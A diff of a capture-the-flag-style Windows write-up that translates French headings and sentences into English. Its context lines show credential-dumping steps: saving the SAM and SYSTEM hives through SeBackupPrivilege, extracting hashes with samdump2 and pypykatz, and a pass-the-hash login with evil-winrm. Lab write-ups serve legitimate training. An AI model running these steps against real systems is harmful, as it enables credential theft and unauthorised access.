@@ -147,7 +147,7 @@ david.orelious
 emily.oscars
 ```
 
-#### Validation des utilisateurs
+#### User validation
 
 We test the password found for all users:
 
@@ -281,7 +281,7 @@ Import-Module .\SeBackupPrivilegeCmdLets.dll
 Import-Module .\SeBackupPrivilegeUtils.dll
 ```
 
-**Sauvegarde des fichiers SAM et SYSTEM**
+**Back up the SAM and SYSTEM files**
 
 We will now save the `SAM` and `SYSTEM` files that contain the user identification information. Use the following commands to save them:
 
@@ -303,9 +303,9 @@ download system
 
 <figure><img src="../../../.gitbook/assets/image (2716).png" alt=""><figcaption></figcaption></figure>
 
-### **Extracting hashs from SAM file**
+### **Extracting hashes from the SAM file**
 
-Use `samdump2` to extract hashs from `SAM` and `SYSTEM` files:
+Use `samdump2` to extract hashes from `SAM` and `SYSTEM` files:
 
 ```bash
 samdump2 system sam
@@ -313,7 +313,7 @@ samdump2 system sam
 
 <figure><img src="../../../.gitbook/assets/image (2718).png" alt=""><figcaption></figcaption></figure>
 
-If this command does not work, you can try with `pypykatz` to extract the hashs directly:
+If this command does not work, you can try `pypykatz` to extract the hashes directly:
 
 ```bash
 pypykatz registry system --sam sam
@@ -321,11 +321,11 @@ pypykatz registry system --sam sam
 
 <figure><img src="../../../.gitbook/assets/image (2717).png" alt=""><figcaption></figcaption></figure>
 
-Cela devrait vous fournir un hachage valide, comme par exemple :
+This should provide a valid hash, for example:
 
 * hash: `2b87e7c93a3e8a0ea4a581937016f341`
 
-### **Pass-the-Hash avec Evil-WinRM**
+### **Pass-the-Hash with Evil-WinRM**
 
 Now that you have the hash, you can use it to perform a "Pass-the-Hash" and connect to the target machine using `evil-winrm`:
 
